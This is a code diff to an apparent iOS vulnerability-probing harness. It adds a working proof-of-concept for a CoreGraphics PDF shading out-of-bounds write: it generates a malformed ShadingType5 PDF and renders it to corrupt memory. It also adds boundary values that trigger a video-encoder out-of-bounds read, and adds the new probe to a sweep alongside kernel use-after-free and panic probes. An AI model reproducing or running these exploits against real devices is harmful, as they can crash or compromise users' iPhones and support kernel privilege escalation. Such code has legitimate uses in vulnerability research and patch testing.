@@ -39,6 +39,7 @@
 #import <CoreMedia/CoreMedia.h>
 #import <CoreVideo/CoreVideo.h>
 #import <CoreML/CoreML.h>
+#import <CoreGraphics/CGPDFDocument.h>
 #import <objc/runtime.h>
 
 static FILE *g_oursword_log = NULL;
@@ -5167,8 +5168,9 @@ static void ave_ntl_probe(void)
     log_line("[i] ave2ntl: CVE-2026-112705 temporal-layers probe start\n");
     sum_line("ave2ntl: NumberOfTemporalLayers probe start");
 
-    const int32_t vals[] = { 16463, 16464, 20000, 65535 };
-    for (int vi = 0; vi < 4; vi++) {
+    // 20066 = last accepted, 20067 = +1 dword OOB (SKVLENT iOS27 PoC)
+    const int32_t vals[] = { 20066, 20067, 16463, 16464, 20000, 65535 };
+    for (int vi = 0; vi < 6; vi++) {
         int32_t ntl = vals[vi];
         VTCompressionSessionRef session = NULL;
         OSStatus st = VTCompressionSessionCreate(
@@ -5189,6 +5191,8 @@ static void ave_ntl_probe(void)
             CFSTR("ExpectedFrameRate"), (__bridge CFTypeRef)@30);
         VTSessionSetProperty(session,
             CFSTR("BaseLayerFrameRate"), (__bridge CFTypeRef)@15);
+        VTSessionSetProperty(session,
+            CFSTR("EncoderUsage"), (__bridge CFTypeRef)@"1");
         OSStatus ps = VTSessionSetProperty(session,
             CFSTR("NumberOfTemporalLayers"), (__bridge CFTypeRef)@(ntl));
         printf("[i] ave2ntl: NTL=%d set st=%d\n", ntl, (int)ps);
@@ -6735,6 +6739,110 @@ static void pmap_refcount_probe(void)
     (void)t0;
 }
 
+// ===== CVE-2026-112611: CoreGraphics PDF ShadingType5 OOB write =====
+// SKVLENT iOS27 PoC port: Type5 shading + multi-output Type2 function
+// writes more components than the per-vertex record holds (userspace OOB
+// write in _cg_shading_type5_draw, fixed only in 27.2 -> live on 18.7.8).
+// Sweep output counts; renderer fault = bug confirmed.
+static NSData *cgshading_build_pdf(int outputs)
+{
+    static const uint8_t pat[5] = {0x40,0x40,0x80,0x80,0xC0};
+    NSMutableData *stream = [NSMutableData dataWithLength:208896];
+    uint8_t *sp = stream.mutableBytes;
+    for (int i = 0; i < 208896; i++) sp[i] = pat[i % 5];
+
+    NSMutableString *list = [NSMutableString string];
+    for (int c = 0; c < outputs; c++) {
+        if (c) [list appendString:@" "];
+        [list appendString:@"0.5"];
+    }
+    NSString *objs[7];
+    objs[1] = @"<< /Type /Catalog /Pages 2 0 R >>";
+    objs[2] = @"<< /Type /Pages /Kids [3 0 R] /Count 1 >>";
+    objs[3] = @"<< /Type /Page /Parent 2 0 R /MediaBox [0 0 200 200] "
+              "/Resources << /Shading << /Sh1 5 0 R >> >> /Contents 4 0 R >>";
+    // obj4 has stream
+    objs[5] = [NSString stringWithFormat:
+        @"<< /ShadingType 5 /ColorSpace /DeviceCMYK /BitsPerCoordinate 8 "
+        @"/BitsPerComponent 8 /VerticesPerRow 136 /Decode [0 200 0 200 0 1] "
+        @"/Function 6 0 R /Length %lu >>",
+        (unsigned long)stream.length];
+    objs[6] = [NSString stringWithFormat:
+        @"<< /FunctionType 2 /Domain [0 1] /N 1 /C0 [%@] /C1 [%@] >>",
+        list, list];
+
+    NSMutableData *out = [NSMutableData data];
+    const char *hdr = "%PDF-1.7\n";
+    [out appendBytes:hdr length:strlen(hdr)];
+    uint8_t magic[6] = {0x25,0xE2,0xE3,0xCF,0xD3,0x0A};
+    [out appendBytes:magic length:6];
+    uint32_t offsets[7] = {0};
+    for (int k = 1; k <= 6; k++) {
+        offsets[k] = (uint32_t)out.length;
+        NSString *head = k == 4
+            ? [NSString stringWithFormat:@"%d 0 obj\n<< /Length 8 >>\nstream\n /Sh1 sh\nendstream", k]
+            : [NSString stringWithFormat:@"%d 0 obj\n%@", k, objs[k]];
+        if (k == 5) {
+            head = [NSString stringWithFormat:@"%d 0 obj\n%@\nstream\n", k, objs[k]];
+        }
+        [out appendData:[head dataUsingEncoding:NSUTF8StringEncoding]];
+        if (k == 5) {
+            [out appendData:stream];
+            const char *es = "\nendstream";
+            [out appendBytes:es length:strlen(es)];
+        }
+        const char *eo = "\nendobj\n";
+        [out appendBytes:eo length:strlen(eo)];
+    }
+    NSMutableString *table = [NSMutableString stringWithString:
+        @"xref\n0 7\n0000000000 65535 f \n"];
+    for (int i = 1; i <= 6; i++)
+        [table appendFormat:@"%010u 00000 n \n", offsets[i]];
+    uint32_t startxref = (uint32_t)out.length;
+    [table appendFormat:@"trailer\n<< /Size 7 /Root 1 0 R >>\nstartxref\n%u\n%%%%EOF\n", startxref];
+    [out appendData:[table dataUsingEncoding:NSUTF8StringEncoding]];
+    return out;
+}
+
+static void cgshading_probe(void)
+{
+    printf("[cgsh] CVE-2026-112611 shading OOB probe start\n");
+    sum_line("cgsh: shading OOB probe start");
+    static const int counts[] = { 5, 8, 16, 32, 64, 96, 127, 136 };
+    for (unsigned ci = 0; ci < sizeof(counts)/sizeof(counts[0]); ci++) {
+        int outputs = counts[ci];
+        NSData *pdf = cgshading_build_pdf(outputs);
+        CGDataProviderRef prov = CGDataProviderCreateWithCFData(
+            (__bridge CFDataRef)pdf);
+        if (!prov) { printf("[cgsh] provider fail\n"); continue; }
+        CGPDFDocumentRef doc = CGPDFDocumentCreateWithProvider(prov);
+        CGDataProviderRelease(prov);
+        if (!doc) { printf("[cgsh] %d outputs: bad PDF\n", outputs); continue; }
+        CGPDFPageRef page = CGPDFDocumentGetPage(doc, 1);
+        if (!page) { printf("[cgsh] %d outputs: no page\n", outputs); CFRelease(doc); continue; }
+
+        // render into bitmap ctx - the OOB happens during shading draw
+        size_t w = 200, h = 200;
+        uint8_t *px = calloc(w * h * 4, 1);
+        CGColorSpaceRef cs = CGColorSpaceCreateDeviceRGB();
+        CGContextRef ctx = CGBitmapContextCreate(px, w, h, 8, w * 4, cs,
+            kCGImageAlphaPremultipliedLast | kCGBitmapByteOrder32Big);
+        CGColorSpaceRelease(cs);
+        if (ctx) {
+            CGContextSetRGBFillColor(ctx, 1, 1, 1, 1);
+            CGContextFillRect(ctx, CGRectMake(0, 0, w, h));
+            CGContextDrawPDFPage(ctx, page);
+            CGContextRelease(ctx);
+        }
+        free(px);
+        CFRelease(doc);
+        printf("[cgsh] outputs=%d rendered - kernel/userspace alive\n", outputs);
+        sum_line("cgsh: outputs=%d drawn ok", outputs);
+    }
+    printf("[cgsh] done\n");
+    sum_line("cgsh: done - no fault");
+}
+
 // ===== aio_krw_probe: XNU AIO kevent UAF -> double-free -> TAILQ write =====
 // Port of XNUTest ex_combined.m (crazymind90 AIO kevent UAF + dsw.m ICMPv6 KRW).
 // Bug: lio_listio registers kevent AFTER enqueue -> aio_return frees entry ->
@@ -7370,6 +7478,7 @@ static void aio_krw_probe(void) {
         SWEEP_PHASE(getattrlist_oob_probe); // 65349 getattrlist slot51 OOB write - may panic
         SWEEP_PHASE(iogpu_uaf_probe);       // 64788 IOGPUFamily kalloc.256 UAF via Metal - LAST (app-abort risk)
         SWEEP_PHASE(mediaremoted_probe);  // 43723 mediaremoted traversal file-write (mobile)
+        SWEEP_PHASE(cgshading_probe);     // 112611 CoreGraphics shading OOB write (userspace, may crash app)
         SWEEP_PHASE(msgpeek_probe);        // SCM_RIGHTS MSG_PEEK cluster-zero PANIC - absolute LAST
 #undef SWEEP_PHASE
         sum_line("=== SWEEP COMPLETE - kernel alive ===");
